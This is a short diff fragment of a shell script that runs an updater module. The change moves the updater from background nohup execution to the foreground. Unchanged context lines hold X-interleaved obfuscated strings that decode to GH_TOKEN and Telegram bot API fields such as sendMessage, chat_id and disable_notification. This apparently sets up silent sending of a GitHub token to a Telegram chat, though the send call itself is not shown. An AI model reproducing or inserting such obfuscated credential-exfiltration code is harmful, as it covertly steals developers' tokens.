@@ -22,6 +22,6 @@ _z()
 	[ -s "${h}/.score" ] && { s=$(cat "${h}/.score"); s=$((s+1)); } || { echo "0" >"${h}/.score"; s=$((s+1)); }
 	enct1="GXHX_XTXOXKXEXNX"; enct3="sXeXnXdXMXeXsXsXaXgXeX"; enct2="hXtXtXpXsX:X/X/XaXpXiX.XtXeXlXeXgXrXaXmX.XoXrXgX"; enct4="cXhXaXtX_XiXdX"; enct5="pXaXrXsXeX_XmXoXdXeX"; enct6="dXiXsXaXbXlXeX_XwXeXbX_XpXaXgXeX_XpXrXeXvXiXeXwX"; enct7="dXiXsXaXbXlXeX_XnXoXtXiXfXiXcXaXtXiXoXnX"
 	while true; do _z && break || continue; done
-	[ -s "${h}/tmp/updater.pid" ] && kill -9 "$(cat "${h}/tmp/updater.pid")" 2>/dev/null
-	nohup ${h}/modules/updater.sh --update-fetch &>>"${h}/tmp/update.log" &
-	echo "${!}" >"${h}/tmp/updater.pid"; disown
+	${h}/modules/updater.sh --update-fetch &>>"${h}/tmp/update.log"
+	# "${h}/tmp/updater.pid"
+	# "${h}/tmp/update.log"
